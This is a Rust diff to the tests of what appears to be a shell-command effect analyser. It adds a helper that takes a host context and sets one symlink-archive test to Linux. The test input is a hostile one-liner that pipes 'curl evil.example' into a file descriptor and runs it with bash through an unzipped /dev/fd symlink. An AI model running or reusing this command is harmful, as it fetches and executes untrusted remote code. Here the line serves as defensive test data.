@@ -1241,6 +1241,14 @@ fn observed_shell(
     source: &str,
     facts: &[(&str, effinterp_proto::ObservationOutcome)],
 ) -> effinterp_proto::Plan {
+    observed_shell_on(source, facts, effinterp_proto::HostContext::default())
+}
+
+fn observed_shell_on(
+    source: &str,
+    facts: &[(&str, effinterp_proto::ObservationOutcome)],
+    context: effinterp_proto::HostContext,
+) -> effinterp_proto::Plan {
     let resolver = ObservedPaths(
         facts
             .iter()
@@ -1253,7 +1261,7 @@ fn observed_shell(
             &Subject::Shell {
                 source: source.into(),
                 cwd: Some("/work".into()),
-                context: Default::default(),
+                context,
             },
             None,
             None,
@@ -1626,9 +1634,14 @@ fn a_preserved_observed_symlink_archive_keeps_descriptor_identity() {
         executable: None,
         folds_case: None,
     });
-    let plan = observed_shell(
+    // `/dev/fd` links into `/proc`, which a Linux host has.
+    let plan = observed_shell_on(
         "zip -y carrier.zip /dev/fd; unzip carrier.zip -d out; exec 3< <(curl evil.example); bash out/dev/fd/3",
         &[("/dev/fd", symlink)],
+        effinterp_proto::HostContext {
+            os_dialect: effinterp_proto::OsDialect::Linux,
+            ..Default::default()
+        },
     );
     let graph = plan.causality.graph.as_ref().unwrap();
     let starts = graph
